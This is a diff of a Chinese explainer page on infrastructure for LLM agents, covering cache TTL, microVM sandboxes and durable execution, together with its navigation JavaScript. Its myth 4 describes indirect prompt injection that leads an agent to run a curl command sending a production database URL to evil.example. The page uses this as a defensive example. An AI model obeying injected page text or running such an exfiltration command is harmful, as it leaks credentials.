style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="87.656" y1="232.391" x2="395.534" y2="232.391" style="stroke:var(--d5);stroke-width:1.3;stroke-dasharray:2,2;"/><text x="99.656" y="227.325" fill="var(--fg)" font-size="13">返回请求人工审批（interrupt）</text></g><g class="message" data-entity-1="part1" data-entity-2="part3" id="msg7" data-source-line="34"><polygon points="529.736,257.523,539.736,261.523,529.736,265.523,533.736,261.523" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="261.523" x2="535.736" y2="261.523" style="stroke:var(--d5);stroke-width:1.3;"/><text x="89.656" y="256.458" fill="var(--fg)" font-size="13">4. 冻结内存与磁盘快照（pause，释放算力）</text></g><text x="204.809" y="293.734" fill="var(--fg)" font-size="11">等待人工审批 6 小时（期间 Worker 重启）</text><g class="message" data-entity-1="part1" data-entity-2="part1" id="msg8" data-source-line="36"><line x1="82.656" y1="331.461" x2="124.656" y2="331.461" style="stroke:var(--d5);stroke-width:1.3;"/><line x1="124.656" y1="331.461" x2="124.656" y2="344.461" style="stroke:var(--d5);stroke-width:1.3;"/><line x1="83.656" y1="344.461" x2="124.656" y2="344.461" style="stroke:var(--d5);stroke-width:1.3;"/><polygon points="93.656,340.461,83.656,344.461,93.656,348.461,89.656,344.461" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><text x="89.656" y="326.395" fill="var(--fg)" font-size="13">5. 新 Worker 重放日志，跳过 1-4 步（0 次重算）</text></g><g class="message" data-entity-1="part1" data-entity-2="part3" id="msg9" data-source-line="37"><polygon points="529.736,369.594,539.736,373.594,529.736,377.594,533.736,373.594" fill="var(--d5)" style="stroke:var(--d5);stroke-width:1;stroke-linejoin:miter;stroke-miterlimit:10;"/><line x1="82.656" y1="373.594" x2="535.736" y2="373.594" style="stroke:var(--d5);stroke-width:1.3;"/><text x="89.656" y="368.528" fill="var(--fg)" font-size="13">6. 从快照毫秒级唤醒（resume）并执行合并</text></g></g><style>text,tspan{font-family:inherit}foreignObject div,foreignObject span,foreignObject p{color:var(--fg)!important;font-family:inherit!important}.edgeLabel,.edgeLabel rect,.labelBkg{fill:var(--bg-soft)!important;background-color:transparent!important}</style></svg>
+        <figcaption><span class="fig-num">图 4</span>推理层靠 TTL 扛住秒级工具停顿，编排器与沙箱靠快照和事件日志扛住小时级挂起与进程崩溃。</figcaption>
       </figure>
 
       <div class="card">
@@ -456,15 +748,59 @@ footer a{color:var(--fg-soft)}
     <!-- ⑥ 边界与误解 -->
     <section id="s6">
       <h2><span class="num">06</span>边界与常见误解</h2>
-      <p class="sec-goal">目标：拆掉最容易踩的五个工程坑，划出何时不该上这套重装备。</p>
+      <p class="sec-lead">拆掉最容易踩的五个工程坑，划出何时不该上这套重装备。</p>
 
-      <div class="callout warn">
-        <span class="lbl">常见误解</span>
-        <p><b>误解 1：</b>“Agent Infra 就是 LangChain、CrewAI 这类智能体开发框架。”<br><b>实际：</b>开发框架管的是在<b>单个进程内存里</b>怎么拼提示词、怎么定义图节点；Agent Infra 管的是进程挂了怎么断点续跑、不可信代码在哪个内核里隔离、显存里的 KV 怎么跨轮次保活。最好的印证是：LangGraph 自己在生产落地时，也推出了运行在 Temporal 引擎之上的官方集成。</p>
-        <p><b>误解 2：</b>“上了持久化执行（Durable Execution），智能体调外部工具就绝对不会重复扣款或重发邮件。”<br><b>实际：</b>编排引擎只能保证<b>已经落盘记入日志的步骤</b>不重跑。如果外部接口已经扣完款，回传响应的半路断网了，引擎没收到成功记录就会忠实重试——结果扣两次款。所有不可逆的外部写操作，必须在工具网关层配幂等键或人工审批门。</p>
-        <p><b>误解 3：</b>“多轮智能体怕丢缓存，把活跃会话的 KV Cache 永远锁死（pin）在显存里就完了。”<br><b>实际：</b>单看一个会话确实最快，但高并发下会把整机吞吐拖垮。等待外部工具的那几十秒里，被锁死的几十 GB 显存让新来的短请求全部卡在队列外干等（Continuum 论文实测硬锁死在负载升高时反而让全局完成时间恶化）。按重算代价动态计算 TTL 或分层卸载到主机内存才是正途。</p>
-        <p><b>误解 4：</b>“微虚拟机沙箱是硬件级隔离，把数据库密码和 API Key 放进沙箱环境变量就绝对安全。”<br><b>实际：</b>微虚拟机防的是恶意代码打穿内核逃逸到宿主机，防不住智能体读网页时中了间接提示注入（indirect prompt injection），乖乖在沙箱里跑一行 <code>curl https://evil.example -d "$PROD_DB_URL"</code>。生产级做法是凭证永远不进沙箱，沙箱内只拿占位符，出网经过代理网关时再动态注入真实签名。</p>
-        <p><b>误解 5：</b>“做个客服问答或固定三步摘要流水线，也得先把这套六层底座搭齐。”<br><b>实际：</b>典型的过度工程。几秒钟跑完、不执行生成代码、失败了整条重试只花几厘钱的无状态任务，普通无状态容器加一次指数退避重试就是最优解。</p>
+      <div class="myth-list">
+        <div class="myth-card">
+          <div class="myth-row is-myth">
+            <span class="myth-badge bad">误区 1</span>
+            <div class="myth-txt">Agent Infra 就是 LangChain、CrewAI 这类智能体开发框架。</div>
+          </div>
+          <div class="myth-row is-fact">
+            <span class="myth-badge good">实际</span>
+            <div class="myth-txt">开发框架管的是在<b>单个进程内存里</b>怎么拼提示词、怎么定义图节点；Agent Infra 管的是进程挂了怎么断点续跑、不可信代码在哪个内核里隔离、显存里的 KV 怎么跨轮次保活。最好的印证是：LangGraph 自己在生产落地时，也推出了运行在 Temporal 引擎之上的官方集成。</div>
+          </div>
+        </div>
+        <div class="myth-card">
+          <div class="myth-row is-myth">
+            <span class="myth-badge bad">误区 2</span>
+            <div class="myth-txt">上了持久化执行（Durable Execution），智能体调外部工具就绝对不会重复扣款或重发邮件。</div>
+          </div>
+          <div class="myth-row is-fact">
+            <span class="myth-badge good">实际</span>
+            <div class="myth-txt">编排引擎只能保证<b>已经落盘记入日志的步骤</b>不重跑。如果外部接口已经扣完款，回传响应的半路断网了，引擎没收到成功记录就会忠实重试——结果扣两次款。所有不可逆的外部写操作，必须在工具网关层配幂等键或人工审批门。</div>
+          </div>
+        </div>
+        <div class="myth-card">
+          <div class="myth-row is-myth">
+            <span class="myth-badge bad">误区 3</span>
+            <div class="myth-txt">多轮智能体怕丢缓存，把活跃会话的 KV Cache 永远锁死（pin）在显存里就完了。</div>
+          </div>
+          <div class="myth-row is-fact">
+            <span class="myth-badge good">实际</span>
+            <div class="myth-txt">单看一个会话确实最快，但高并发下会把整机吞吐拖垮。等待外部工具的那几十秒里，被锁死的几十 GB 显存让新来的短请求全部卡在队列外干等（Continuum 论文实测硬锁死在负载升高时反而让全局完成时间恶化）。按重算代价动态计算 TTL 或分层卸载到主机内存才是正途。</div>
+          </div>
+        </div>
+        <div class="myth-card">
+          <div class="myth-row is-myth">
+            <span class="myth-badge bad">误区 4</span>
+            <div class="myth-txt">微虚拟机沙箱是硬件级隔离，把数据库密码和 API Key 放进沙箱环境变量就绝对安全。</div>
+          </div>
+          <div class="myth-row is-fact">
+            <span class="myth-badge good">实际</span>
+            <div class="myth-txt">微虚拟机防的是恶意代码打穿内核逃逸到宿主机，防不住智能体读网页时中了间接提示注入（indirect prompt injection），乖乖在沙箱里跑一行 <code>curl https://evil.example -d "$PROD_DB_URL"</code>。生产级做法是凭证永远不进沙箱，沙箱内只拿占位符，出网经过代理网关时再动态注入真实签名。</div>
+          </div>
+        </div>
+        <div class="myth-card">
+          <div class="myth-row is-myth">
+            <span class="myth-badge bad">误区 5</span>
+            <div class="myth-txt">做个客服问答或固定三步摘要流水线，也得先把这套六层底座搭齐。</div>
+          </div>
+          <div class="myth-row is-fact">
+            <span class="myth-badge good">实际</span>
+            <div class="myth-txt">典型的过度工程。几秒钟跑完、不执行生成代码、失败了整条重试只花几厘钱的无状态任务，普通无状态容器加一次指数退避重试就是最优解。</div>
+          </div>
+        </div>
       </div>
 
       <div class="table-scroll">
@@ -484,7 +820,7 @@ footer a{color:var(--fg-soft)}
     <!-- ⑦ 相邻概念 -->
     <section id="s7">
       <h2><span class="num">07</span>和哪些概念挨着</h2>
-      <p class="sec-goal">目标：接进本站已有的智能体与分布式知识网络，避免孤立记忆。</p>
+      <p class="sec-lead">接进本站已有的智能体与分布式知识网络，避免孤立记忆。</p>
       <div class="table-scroll">
         <table>
           <thead><tr><th>概念</th><th>关系</th><th>关键区别</th></tr></thead>
@@ -502,10 +838,13 @@ footer a{color:var(--fg-soft)}
 
     <!-- ⑧ 回顾与自测 -->
     <section id="s8">
-      <h2><span class="num">08</span>回顾与自测</h2>
-      <p class="sec-goal">目标：合上正文主动回忆三次，检验是否真正掌握了取舍边界。</p>
+      <div class="sec-head">
+        <h2><span class="num">08</span>回顾与自测</h2>
+        <button class="quiz-toggle-all" id="quizToggleAll" type="button">展开全部解析</button>
+      </div>
+      <p class="sec-lead">合上解析主动回忆三次，检验是否真正掌握了缓存、幂等与隔离的取舍边界。</p>
       <div class="callout ok">
-        <span class="lbl">一页速查</span>
+        <span class="lbl"><svg viewBox="0 0 24 24"><path d="M9 11l3 3L22 4"/><path d="M21 12v7a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h11"/></svg>一页速查</span>
         <ul style="margin:0">
           <li>核心矛盾：传统云假设请求<b>短促、无状态、可信</b>；智能体负载<b>长周期、常停顿、爱分叉、执行不可信代码</b>。</li>
           <li>六层原语：程序感知推理（KV TTL / 分层缓存）· 可快照微沙箱（MicroVM + Pause/Fork）· 持久化编排（Replay / Checkpoint）· 可分叉存储与时序记忆 · 纵横双协议（MCP + A2A）与语义追踪 · 全异步 RL 环境池。</li>
@@ -539,7 +878,7 @@ footer a{color:var(--fg-soft)}
     <!-- ⑨ 延伸 -->
     <section id="s9">
       <h2><span class="num">09</span>想再深入</h2>
-      <p class="sec-goal">目标：从系统顶会论文与核心开源实现继续往下挖。</p>
+      <p class="sec-lead">从系统顶会论文与核心开源实现继续往下挖。</p>
       <ul>
         <li><a href="https://arxiv.org/abs/2502.13965">Luo et al., <i>Autellix: An Efficient Serving Engine for LLM Agents as General Programs</i>（arXiv:2502.13965）</a> — 把智能体建模为动态程序图做非预知调度，理解“为什么单请求级调度会产生程序级队头阻塞”的首选论文。</li>
         <li><a href="https://arxiv.org/abs/2511.02230">Li et al., <i>Continuum: Efficient and Robust Multi-Turn LLM Agent Scheduling with KV Cache Time-to-Live</i>（arXiv:2511.02230）</a> — 专门剖析工具调用间隙的 KV Cache 驱逐困境，给出了 TTL 驻留策略与 SWE-bench 实测数据。</li>
@@ -553,14 +892,16 @@ footer a{color:var(--fg-soft)}
   </main>
 
   <footer>
-    <span>原始提问见同目录 <a href="./input.md">input.md</a>，纯文本版见 <a href="./output.md">output.md</a></span>
-    <span><a href="../index.html">← 领域索引</a> · <a href="../../index.html">总索引</a></span>
+    <span>归档源文件：<a href="./input.md">input.md</a> · <a href="./output.md">output.md</a></span>
+    <span class="footer-nav">
+      <a href="../index.html">← 领域索引</a>
+      <a href="../../index.html">总索引</a>
+    </span>
   </footer>
 </div>
 
-<!-- 章节导航：轨道即阅读进度条，可点可拖 -->
 <nav class="rail" id="rail" aria-label="章节导航与阅读进度">
-  <div class="rail-inner">
+  <div class="rail-inner" id="railInner">
     <div class="rail-track" id="railTrack">
       <div class="rail-fill" id="railFill"></div>
       <div class="rail-thumb" id="railThumb" tabindex="0" role="slider"
@@ -578,106 +919,275 @@ footer a{color:var(--fg-soft)}
   </div>
 </nav>
 
-<button class="theme-btn" id="themeBtn" title="切换主题" aria-label="切换深浅色主题">◐</button>
+<button class="toc-fab" id="tocFab" type="button" aria-label="打开章节目录">
+  <span class="fab-pct" id="fabPct">0%</span>
+  <span class="fab-cur" id="fabCur">01 · 一句话讲清</span>
+</button>
+<div class="toc-sheet-mask" id="tocMask"></div>
+<div class="toc-sheet" id="tocSheet" role="dialog" aria-label="章节目录">
+  <div class="toc-sheet-head">
+    <span>章节目录</span>
+    <button class="toc-sheet-close" id="tocClose" type="button" aria-label="关闭">✕</button>
+  </div>
+  <ul class="toc-sheet-list" id="tocSheetList"></ul>
+</div>
+
 <script>
-/* 主题切换 */
+/* 1. 主题切换（全站统一右上角按钮，实时同步太阳/月亮图标与文本） */
 (function(){
-  var root=document.documentElement, btn=document.getElementById('themeBtn');
-  var saved=null; try{saved=localStorage.getItem('kg-theme')}catch(e){}
-  if(saved){root.setAttribute('data-theme',saved)}
-  btn.addEventListener('click',function(){
-    var cur=root.getAttribute('data-theme');
-    if(cur!=='dark'&&cur!=='light'){
-      cur=matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';
-    }
-    var next=cur==='dark'?'light':'dark';
-    root.setAttribute('data-theme',next);
-    try{localStorage.setItem('kg-theme',next)}catch(e){}
+  var root = document.documentElement,
+      btn  = document.getElementById('themeBtn'),
+      icon = document.getElementById('themeIcon'),
+      txt  = document.getElementById('themeText');
+  if (!btn) return;
+  var sunSvg  = '<svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="4"/><path d="M12 2v2M12 20v2M4.93 4.93l1.41 1.41M17.66 17.66l1.41 1.41M2 12h2M20 12h2M4.93 19.07l1.41-1.41M17.66 6.34l1.41-1.41"/></svg>';
+  var moonSvg = '<svg viewBox="0 0 24 24"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/></svg>';
+  function effectiveTheme(){
+    var cur = root.getAttribute('data-theme');
+    if (cur === 'dark' || cur === 'light') return cur;
+    return matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+  }
+  function syncBtn(){
+    var t = effectiveTheme();
+    if (icon) icon.innerHTML = t === 'dark' ? moonSvg : sunSvg;
+    if (txt)  txt.textContent = t === 'dark' ? '深色' : '浅色';
+  }
+  try {
+    var saved = localStorage.getItem('kg-theme');
+    if (saved) root.setAttribute('data-theme', saved);
+  } catch(e){}
+  syncBtn();
+  matchMedia('(prefers-color-scheme: dark)').addEventListener('change', syncBtn);
+  btn.addEventListener('click', function(){
+    var next = effectiveTheme() === 'dark' ? 'light' : 'dark';
+    root.setAttribute('data-theme', next);
+    try { localStorage.setItem('kg-theme', next); } catch(e){}
+    syncBtn();
   });
 })();
 
-/* 章节导航轨道：进度显示 + 点击跳转 + 拖动定位 + 键盘操作 */
+/* 2. 代码块一键复制 */
 (function(){
-  var rail=document.getElementById('rail');
-  if(!rail) return;
-  var track=document.getElementById('railTrack'),
-      fill=document.getElementById('railFill'),
-      thumb=document.getElementById('railThumb'),
-      items=[].slice.call(rail.querySelectorAll('.rail-item')),
-      secs=items.map(function(a){return document.getElementById(a.getAttribute('href').slice(1))});
+  document.querySelectorAll('[data-copy]').forEach(function(btn){
+    btn.addEventListener('click', function(){
+      var box = btn.closest('.code-box');
+      var pre = box && box.querySelector('pre');
+      if (!pre || !navigator.clipboard) return;
+      navigator.clipboard.writeText(pre.textContent).then(function(){
+        var old = btn.textContent;
+        btn.textContent = '已复制 ✓';
+        btn.classList.add('copied');
+        setTimeout(function(){ btn.textContent = old; btn.classList.remove('copied'); }, 1600);
+      });
+    });
+  });
+})();
 
-  function docH(){return Math.max(1,document.documentElement.scrollHeight-window.innerHeight)}
-  function topOf(el){return el.getBoundingClientRect().top+window.scrollY}
+/* 3. 自测题全部展开 / 收起 */
+(function(){
+  var toggleBtn = document.getElementById('quizToggleAll');
+  var quizzes = [].slice.call(document.querySelectorAll('details.quiz'));
+  if (!toggleBtn || !quizzes.length) return;
+  function syncQuizBtn(){
+    var allOpen = quizzes.every(function(q){ return q.open; });
+    toggleBtn.textContent = allOpen ? '收起全部解析' : '展开全部解析';
+  }
+  toggleBtn.addEventListener('click', function(){
+    var allOpen = quizzes.every(function(q){ return q.open; });
+    quizzes.forEach(function(q){ q.open = !allOpen; });
+    syncQuizBtn();
+  });
+  quizzes.forEach(function(q){ q.addEventListener('toggle', syncQuizBtn); });
+})();
+
+/* 4. 章节导航：双向防碰撞松弛 + 分段插值同步 + ResizeObserver + 窄屏底部抽屉 + 键盘支持 */
+(function(){
+  var rail   = document.getElementById('rail');
+  if (!rail) return;
+  var inner  = document.getElementById('railInner'),
+      track  = document.getElementById('railTrack'),
+      fill   = document.getElementById('railFill'),
+      thumb  = document.getElementById('railThumb'),
+      topBar = document.getElementById('topBar'),
+      fab    = document.getElementById('tocFab'),
+      fabPct = document.getElementById('fabPct'),
+      fabCur = document.getElementById('fabCur'),
+      mask   = document.getElementById('tocMask'),
+      closeB = document.getElementById('tocClose'),
+      sList  = document.getElementById('tocSheetList');
+
+  var items = [].slice.call(rail.querySelectorAll('.rail-item'));
+  var secs  = items.map(function(a){ return document.getElementById(a.getAttribute('href').slice(1)); });
+  var pos   = [];
+  var trig  = [];
+
+  var sheetLinks = items.map(function(a, i){
+    var num = String(i + 1).padStart(2, '0');
+    var title = a.querySelector('.lbl').textContent.trim();
+    var li = document.createElement('li');
+    var link = document.createElement('a');
+    link.href = a.getAttribute('href');
+    link.innerHTML = '<span class="snum">' + num + '</span><span>' + title + '</span><span class="scheck">✓</span>';
+    link.addEventListener('click', function(){ document.body.classList.remove('sheet-open'); });
+    if (sList) { li.appendChild(link); sList.appendChild(li); }
+    return { link: link, label: num + ' · ' + title };
+  });
+
+  function closeSheet(){ document.body.classList.remove('sheet-open'); }
+  if (fab)    fab.addEventListener('click', function(){ document.body.classList.toggle('sheet-open'); });
+  if (mask)   mask.addEventListener('click', closeSheet);
+  if (closeB) closeB.addEventListener('click', closeSheet);
+  addEventListener('keydown', function(e){ if (e.key === 'Escape') closeSheet(); });
+
+  function docH(){ return Math.max(1, document.documentElement.scrollHeight - window.innerHeight); }
+  function topOf(el){ return el.getBoundingClientRect().top + window.scrollY; }
 
   function layout(){
-    var H=docH();
-    items.forEach(function(a,i){
-      if(!secs[i]) return;
-      a.style.top=(Math.min(1,Math.max(0,topOf(secs[i])/H))*100)+'%';
+    var H = docH();
+    var totalH = Math.max(1, document.documentElement.scrollHeight);
+    var firstTop = secs[0] ? topOf(secs[0]) : 0;
+    var span = Math.max(1, totalH - firstTop - 100);
+    var trackPx = (inner && inner.getBoundingClientRect().height) || 560;
+    var minGap = Math.min(0.10, 28 / trackPx);
+
+    pos = secs.map(function(s){
+      if (!s) return 0;
+      return Math.min(0.96, Math.max(0.02, (topOf(s) - firstTop) / span));
     });
+    for (var i = 1; i < pos.length; i++) {
+      if (pos[i] - pos[i - 1] < minGap) pos[i] = pos[i - 1] + minGap;
+    }
+    if (pos.length && pos[pos.length - 1] > 0.96) {
+      pos[pos.length - 1] = 0.96;
+      for (var j = pos.length - 2; j >= 0; j--) {
+        if (pos[j + 1] - pos[j] < minGap) pos[j] = Math.max(0.02, pos[j + 1] - minGap);
+      }
+    }
+    items.forEach(function(a, idx){ a.style.top = (pos[idx] * 100) + '%'; });
+
+    trig = secs.map(function(s, idx){
+      if (!s || idx === 0) return 0;
+      return Math.max(0, topOf(s) - window.innerHeight * 0.28);
+    });
+    if (trig.length > 1 && trig[trig.length - 1] > H - 8) {
+      trig[trig.length - 1] = H - 8;
+      for (var k = trig.length - 2; k >= 1; k--) {
+        if (trig[k] >= trig[k + 1] - 24) trig[k] = Math.max(0, trig[k + 1] - 40);
+      }
+    }
     update();
   }
 
-  var ticking=0;
-  function update(){
-    var H=docH(), p=Math.min(1,Math.max(0,window.scrollY/H));
-    fill.style.height=(p*100)+'%';
-    thumb.style.top=(p*100)+'%';
-    thumb.setAttribute('aria-valuenow',Math.round(p*100));
-    var act=0, edge=window.innerHeight*0.34;
-    for(var i=0;i<secs.length;i++){
-      if(secs[i]&&secs[i].getBoundingClientRect().top<=edge) act=i;
+  function scrollToRailPct(y){
+    var H = docH();
+    if (y <= 0) return 0;
+    if (y >= H) return 1;
+    var ptsY = [0].concat(trig.slice(1), [H]);
+    var ptsP = [pos[0] || 0.02].concat(pos.slice(1), [1]);
+    for (var i = 0; i < ptsY.length - 1; i++) {
+      if (y <= ptsY[i + 1]) {
+        var spanY = Math.max(1, ptsY[i + 1] - ptsY[i]);
+        var t = (y - ptsY[i]) / spanY;
+        return ptsP[i] + t * (ptsP[i + 1] - ptsP[i]);
+      }
     }
-    items.forEach(function(a,i){
-      a.classList.toggle('active',i===act);
-      a.classList.toggle('done',i<act);
-      if(i===act){a.setAttribute('aria-current','true')}else{a.removeAttribute('aria-current')}
-    });
-    if(items[act]) thumb.setAttribute('aria-valuetext',items[act].textContent.trim());
+    return 1;
   }
 
-  addEventListener('scroll',function(){
-    if(!ticking) ticking=requestAnimationFrame(function(){ticking=0;update()});
-  },{passive:true});
-  addEventListener('resize',layout);
-  addEventListener('load',layout);
-  if(document.fonts&&document.fonts.ready) document.fonts.ready.then(layout);
+  function railPctToScroll(p){
+    var H = docH();
+    if (p <= (pos[0] || 0.02)) return 0;
+    if (p >= 1) return H;
+    var ptsY = [0].concat(trig.slice(1), [H]);
+    var ptsP = [pos[0] || 0.02].concat(pos.slice(1), [1]);
+    for (var i = 0; i < ptsP.length - 1; i++) {
+      if (p <= ptsP[i + 1]) {
+        var spanP = Math.max(0.0001, ptsP[i + 1] - ptsP[i]);
+        var t = (p - ptsP[i]) / spanP;
+        return ptsY[i] + t * (ptsY[i + 1] - ptsY[i]);
+      }
+    }
+    return H;
+  }
 
-  /* 拖动定位 */
-  var dragging=false;
-  function scrubTo(y){
-    var r=track.getBoundingClientRect();
-    window.scrollTo(0,Math.min(1,Math.max(0,(y-r.top)/r.height))*docH());
+  var ticking = 0;
+  function update(){
+    var H = docH(), y = window.scrollY;
+    var rawPct = Math.min(1, Math.max(0, y / H));
+    var railP  = scrollToRailPct(y);
+
+    fill.style.height = (railP * 100) + '%';
+    thumb.style.top   = (railP * 100) + '%';
+    if (topBar) topBar.style.width = (rawPct * 100) + '%';
+
+    var pctInt = Math.round(rawPct * 100);
+    thumb.setAttribute('aria-valuenow', pctInt);
+    if (fabPct) fabPct.textContent = pctInt + '%';
+
+    var act = 0;
+    for (var i = 0; i < trig.length; i++) {
+      if (y >= trig[i] - 2) act = i;
+    }
+    items.forEach(function(a, i){
+      a.classList.toggle('active', i === act);
+      a.classList.toggle('done', i < act);
+      if (i === act) a.setAttribute('aria-current', 'true'); else a.removeAttribute('aria-current');
+    });
+    sheetLinks.forEach(function(s, i){
+      s.link.classList.toggle('active', i === act);
+      s.link.classList.toggle('done', i < act);
+    });
+    if (sheetLinks[act]) {
+      if (fabCur) fabCur.textContent = sheetLinks[act].label;
+      thumb.setAttribute('aria-valuetext', sheetLinks[act].label);
+    }
+  }
+
+  addEventListener('scroll', function(){
+    if (!ticking) ticking = requestAnimationFrame(function(){ ticking = 0; update(); });
+  }, { passive: true });
+  addEventListener('resize', layout);
+  addEventListener('load', layout);
+  if (document.fonts && document.fonts.ready) document.fonts.ready.then(layout);
+  if (window.ResizeObserver) {
+    new ResizeObserver(function(){ layout(); }).observe(document.body);
+  }
+
+  var dragging = false;
+  function scrubTo(clientY){
+    var r = track.getBoundingClientRect();
+    var p = Math.min(1, Math.max(0, (clientY - r.top) / r.height));
+    window.scrollTo(0, railPctToScroll(p));
   }
   function down(e){
-    dragging=true; rail.classList.add('dragging');
-    if(e.pointerId!==undefined&&e.currentTarget.setPointerCapture){
-      try{e.currentTarget.setPointerCapture(e.pointerId)}catch(_){}
+    dragging = true; rail.classList.add('dragging');
+    if (e.pointerId !== undefined && e.currentTarget.setPointerCapture) {
+      try { e.currentTarget.setPointerCapture(e.pointerId); } catch(_){}
     }
     scrubTo(e.clientY); e.preventDefault();
   }
-  track.addEventListener('pointerdown',down);
-  thumb.addEventListener('pointerdown',down);
-  addEventListener('pointermove',function(e){if(dragging){scrubTo(e.clientY);e.preventDefault()}});
-  ['pointerup','pointercancel'].forEach(function(ev){
-    addEventListener(ev,function(){dragging=false;rail.classList.remove('dragging')});
+  track.addEventListener('pointerdown', down);
+  thumb.addEventListener('pointerdown', down);
+  addEventListener('pointermove', function(e){ if (dragging) { scrubTo(e.clientY); e.preventDefault(); } });
+  ['pointerup', 'pointercancel'].forEach(function(ev){
+    addEventListener(ev, function(){ dragging = false; rail.classList.remove('dragging'); });
   });
 
-  /* 键盘：方向键微调，PageUp/Down 跳章节，Home/End 到首尾 */
-  thumb.addEventListener('keydown',function(e){
-    var H=docH(), y=window.scrollY, step=H*0.05, k=e.key, cur=0, i;
-    if(k==='PageDown'||k==='PageUp'){
-      for(i=0;i<secs.length;i++) if(secs[i]&&topOf(secs[i])<=window.scrollY+4) cur=i;
-      var t=secs[Math.min(secs.length-1,Math.max(0,cur+(k==='PageDown'?1:-1)))];
-      if(t){t.scrollIntoView({behavior:'smooth'}); e.preventDefault()}
+  /* 键盘支持：方向键微调，PageUp/PageDown 跳章节，Home/End 到首尾 */
+  thumb.addEventListener('keydown', function(e){
+    var H = docH(), y = window.scrollY, step = H * 0.05, k = e.key, cur = 0, i;
+    if (k === 'PageDown' || k === 'PageUp') {
+      for (i = 0; i < trig.length; i++) if (y >= trig[i] - 4) cur = i;
+      var t = secs[Math.min(secs.length - 1, Math.max(0, cur + (k === 'PageDown' ? 1 : -1)))];
+      if (t) { t.scrollIntoView({ behavior: 'smooth' }); e.preventDefault(); }
       return;
     }
-    if(k==='ArrowDown'||k==='ArrowRight') y+=step;
-    else if(k==='ArrowUp'||k==='ArrowLeft') y-=step;
-    else if(k==='Home') y=0;
-    else if(k==='End') y=H;
+    if (k === 'ArrowDown' || k === 'ArrowRight') y += step;
+    else if (k === 'ArrowUp' || k === 'ArrowLeft') y -= step;
+    else if (k === 'Home') y = 0;
+    else if (k === 'End') y = H;
     else return;
-    window.scrollTo(0,Math.min(H,Math.max(0,y))); e.preventDefault();
+    window.scrollTo(0, Math.min(H, Math.max(0, y))); e.preventDefault();
   });
 
   layout();
